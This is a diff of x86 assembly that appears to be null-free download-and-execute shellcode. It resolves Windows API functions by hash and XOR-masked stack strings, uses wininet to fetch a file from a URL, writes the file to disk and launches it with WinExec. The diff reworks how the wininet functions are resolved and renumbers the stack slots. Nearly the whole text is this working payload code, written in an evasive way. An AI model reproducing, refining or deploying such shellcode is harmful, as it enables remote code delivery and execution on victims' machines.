@@ -149,42 +149,48 @@ main:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
-    ; LoadLibraryA  [ebp-0x28]
-    mov  eax, 0xec0e4e8e
+    ; GetProcAddress  [ebp-0x28]
+    mov  eax, 0x7d0cfdab
+    xor  eax, 0x01010101
     call resolve_export_by_hash
     mov  [ebp-0x28], eax
 
-    ; VirtualAlloc  [ebp-0x34]
+    ; LoadLibraryA  [ebp-0x2c]
+    mov  eax, 0xec0e4e8e
+    call resolve_export_by_hash
+    mov  [ebp-0x2c], eax
+
+    ; VirtualAlloc  [ebp-0x38]
     mov  eax, 0x91afca54
     call resolve_export_by_hash
-    mov  [ebp-0x34], eax
+    mov  [ebp-0x38], eax
 
-    ; CreateFileA  [ebp-0x40]
+    ; CreateFileA  [ebp-0x44]
     mov  eax, 0x7d0116a4
-    xor  eax, 0x01010101
-    call resolve_export_by_hash
-    mov  [ebp-0x40], eax
-
-    ; WriteFile  [ebp-0x44]
-    mov  eax, 0xe90b781e
     xor  eax, 0x01010101
     call resolve_export_by_hash
     mov  [ebp-0x44], eax
 
-    ; CloseHandle  [ebp-0x48]
-    mov  eax, 0x0ffd97fb
+    ; WriteFile  [ebp-0x48]
+    mov  eax, 0xe90b781e
+    xor  eax, 0x01010101
     call resolve_export_by_hash
     mov  [ebp-0x48], eax
 
-    ; WinExec  [ebp-0x4c]
-    mov  eax, 0x0e8afe98
+    ; CloseHandle  [ebp-0x4c]
+    mov  eax, 0x0ffd97fb
     call resolve_export_by_hash
     mov  [ebp-0x4c], eax
 
-    ; ExitProcess  [ebp-0x50]
-    mov  eax, 0x73e2d87e
+    ; WinExec  [ebp-0x50]
+    mov  eax, 0x0e8afe98
     call resolve_export_by_hash
     mov  [ebp-0x50], eax
+
+    ; ExitProcess  [ebp-0x54]
+    mov  eax, 0x73e2d87e
+    call resolve_export_by_hash
+    mov  [ebp-0x54], eax
 
 ; -- Loading wininet.dll via LoadLibraryA --
 
@@ -197,38 +203,84 @@ main:
     push 0x696e6977
     mov  esi, esp        ; ESI = "wininet.dll"
     push esi                    ; lpLibFileName = &wininet.dll
-    call dword ptr [ebp-0x28]
+    call dword ptr [ebp-0x2c]
     mov  [ebp-0x24], eax
     ; wininet.dll base
     add  esp, 0x0c
     ; pop string from stack
 
-    mov  ebx, [ebp-0x24]
-    call get_export_directory
-    call get_export_tables
-    call save_export_context
+; -- wininet.dll (GetProcAddress) ----------------------------------
 
-; -- wininet.dll (LoadLibraryA) ------------------------------------
+    ; InternetOpenA  [ebp-0x30]
+; emit_push: "InternetOpenA" (null-safe)
+; ESP = pointer to "InternetOpenA\0" after pushes
 
-    ; InternetOpenA  [ebp-0x2c]
-    mov  eax, 0x57e84429
-    call resolve_export_by_hash
-    mov  [ebp-0x2c], eax
-
-    ; InternetOpenUrlA  [ebp-0x30]
-    mov  eax, 0x7e0fed49
-    call resolve_export_by_hash
+    push 0x01010140
+    xor  dword ptr [esp], 0x01010101
+    push 0x6e65704f
+    push 0x74656e72
+    push 0x65746e49
+    mov  esi, esp        ; ESI = "InternetOpenA"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = wininet.dll
+    call dword ptr [ebp-0x28]
     mov  [ebp-0x30], eax
+    add  esp, 0x10
 
-    ; InternetReadFile  [ebp-0x38]
-    mov  eax, 0x5fe34b8b
-    call resolve_export_by_hash
-    mov  [ebp-0x38], eax
+    ; InternetOpenUrlA  [ebp-0x34]
+; emit_push: "InternetOpenUrlA" (null-safe)
+; ESP = pointer to "InternetOpenUrlA\0" after pushes
 
-    ; InternetCloseHandle  [ebp-0x3c]
-    mov  eax, 0xfa9b69c7
-    call resolve_export_by_hash
+    xor  eax, eax
+    push eax
+    push 0x416c7255
+    push 0x6e65704f
+    push 0x74656e72
+    push 0x65746e49
+    mov  esi, esp        ; ESI = "InternetOpenUrlA"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = wininet.dll
+    call dword ptr [ebp-0x28]
+    mov  [ebp-0x34], eax
+    add  esp, 0x14
+
+    ; InternetReadFile  [ebp-0x3c]
+; emit_push: "InternetReadFile" (null-safe)
+; ESP = pointer to "InternetReadFile\0" after pushes
+
+    xor  eax, eax
+    push eax
+    push 0x656c6946
+    push 0x64616552
+    push 0x74656e72
+    push 0x65746e49
+    mov  esi, esp        ; ESI = "InternetReadFile"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = wininet.dll
+    call dword ptr [ebp-0x28]
     mov  [ebp-0x3c], eax
+    add  esp, 0x14
+
+    ; InternetCloseHandle  [ebp-0x40]
+; emit_push: "InternetCloseHandle" (null-safe)
+; ESP = pointer to "InternetCloseHandle\0" after pushes
+
+    push 0x01646d65
+    xor  dword ptr [esp], 0x01010101
+    push 0x6e614865
+    push 0x736f6c43
+    push 0x74656e72
+    push 0x65746e49
+    mov  esi, esp        ; ESI = "InternetCloseHandle"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = wininet.dll
+    call dword ptr [ebp-0x28]
+    mov  [ebp-0x40], eax
+    add  esp, 0x14
 
 ; -- String Construction --
 
@@ -298,7 +350,7 @@ wf_success:
     ; ExitProcess(uExitCode)
     xor  eax, eax
     push eax                      ; uExitCode
-    call dword ptr [ebp-0x50]
+    call dword ptr [ebp-0x54]
 wf_hang_0:
     jmp  wf_hang_0
 
@@ -308,7 +360,7 @@ wf_fail:
     mov  eax, 0x01010103
     xor  eax, 0x01010102
     push eax                      ; uExitCode
-    call dword ptr [ebp-0x50]
+    call dword ptr [ebp-0x54]
 wf_hang_1:
     jmp  wf_hang_1
 
@@ -326,10 +378,10 @@ wf_entry:
     push eax                      ; arg1
     lea  eax, [ebp-0x10c]
     push eax                      ; arg0
-    call dword ptr [ebp-0x2c]
-    mov  [ebp-0x5c], eax
+    call dword ptr [ebp-0x30]
+    mov  [ebp-0x60], eax
     ; -> inet_session
-    mov  eax, [ebp-0x5c]
+    mov  eax, [ebp-0x60]
     test eax, eax
     jnz  wf_open_url
     jmp  wf_fail
@@ -347,12 +399,12 @@ wf_open_url:
     push eax                      ; arg2
     lea  eax, [ebp-0x130]
     push eax                      ; arg1
-    mov  eax, [ebp-0x5c]
-    push eax                      ; arg0
-    call dword ptr [ebp-0x30]
-    mov  [ebp-0x60], eax
-    ; -> inet_url
     mov  eax, [ebp-0x60]
+    push eax                      ; arg0
+    call dword ptr [ebp-0x34]
+    mov  [ebp-0x64], eax
+    ; -> inet_url
+    mov  eax, [ebp-0x64]
     test eax, eax
     jnz  wf_alloc_buffer
     jmp  wf_fail
@@ -371,10 +423,10 @@ wf_alloc_buffer:
     push eax                      ; arg1
     xor  eax, eax
     push eax                      ; arg0
-    call dword ptr [ebp-0x34]
-    mov  [ebp-0x64], eax
+    call dword ptr [ebp-0x38]
+    mov  [ebp-0x68], eax
     ; -> virt_buf
-    mov  eax, [ebp-0x64]
+    mov  eax, [ebp-0x68]
     test eax, eax
     jnz  wf_read_loop
     jmp  wf_fail
@@ -382,19 +434,19 @@ wf_alloc_buffer:
 wf_read_loop:
 
     ; InternetReadFile
-    lea  eax, [ebp-0x58]
+    lea  eax, [ebp-0x5c]
     push eax                      ; arg3
     mov  eax, 0x01110101
     xor  eax, 0x01010101
     push eax                      ; arg2
-    mov  eax, [ebp-0x64]
+    mov  eax, [ebp-0x68]
     push eax                      ; arg1
-    mov  eax, [ebp-0x60]
+    mov  eax, [ebp-0x64]
     push eax                      ; arg0
-    call dword ptr [ebp-0x38]
-    mov  [ebp-0x68], eax
+    call dword ptr [ebp-0x3c]
+    mov  [ebp-0x6c], eax
     ; -> read_ret
-    mov  eax, [ebp-0x58]
+    mov  eax, [ebp-0x5c]
     test eax, eax
     jnz  wf_close_handles
     jmp  wf_fail
@@ -402,15 +454,14 @@ wf_read_loop:
 wf_close_handles:
 
     ; InternetCloseHandle
-    mov  eax, [ebp-0x60]
+    mov  eax, [ebp-0x64]
     push eax                      ; arg0
-    call dword ptr [ebp-0x3c]
+    call dword ptr [ebp-0x40]
 
     ; InternetCloseHandle
-    mov  eax, [ebp-0x5c]
+    mov  eax, [ebp-0x60]
     push eax                      ; arg0
-    call dword ptr [ebp-0x3c]
-    jmp  wf_write_file
+    call dword ptr [ebp-0x40]
 
 wf_write_file:
 
@@ -432,10 +483,10 @@ wf_write_file:
     push eax                      ; arg1
     lea  eax, [ebp-0x13c]
     push eax                      ; arg0
-    call dword ptr [ebp-0x40]
-    mov  [ebp-0x6c], eax
+    call dword ptr [ebp-0x44]
+    mov  [ebp-0x70], eax
     ; -> file_handle
-    mov  eax, [ebp-0x6c]
+    mov  eax, [ebp-0x70]
     mov  ecx, 0xffffffff
     cmp  eax, ecx
     jne  wf_do_write
@@ -446,21 +497,20 @@ wf_do_write:
     ; WriteFile
     xor  eax, eax
     push eax                      ; arg4
-    lea  eax, [ebp-0x54]
+    lea  eax, [ebp-0x58]
     push eax                      ; arg3
-    mov  eax, [ebp-0x58]
+    mov  eax, [ebp-0x5c]
     push eax                      ; arg2
-    mov  eax, [ebp-0x64]
+    mov  eax, [ebp-0x68]
     push eax                      ; arg1
-    mov  eax, [ebp-0x6c]
-    push eax                      ; arg0
-    call dword ptr [ebp-0x44]
-
-    ; CloseHandle
-    mov  eax, [ebp-0x6c]
+    mov  eax, [ebp-0x70]
     push eax                      ; arg0
     call dword ptr [ebp-0x48]
-    jmp  wf_exec_payload
+
+    ; CloseHandle
+    mov  eax, [ebp-0x70]
+    push eax                      ; arg0
+    call dword ptr [ebp-0x4c]
 
 wf_exec_payload:
 
@@ -469,10 +519,10 @@ wf_exec_payload:
     push eax                      ; uCmdShow
     lea  eax, [ebp-0x13c]
     push eax                      ; lpCmdLine
-    call dword ptr [ebp-0x4c]
-    mov  [ebp-0x70], eax
+    call dword ptr [ebp-0x50]
+    mov  [ebp-0x74], eax
     ; -> exec_ret
-    mov  eax, [ebp-0x70]
+    mov  eax, [ebp-0x74]
     test eax, eax
     jnz  wf_success
     jmp  wf_fail
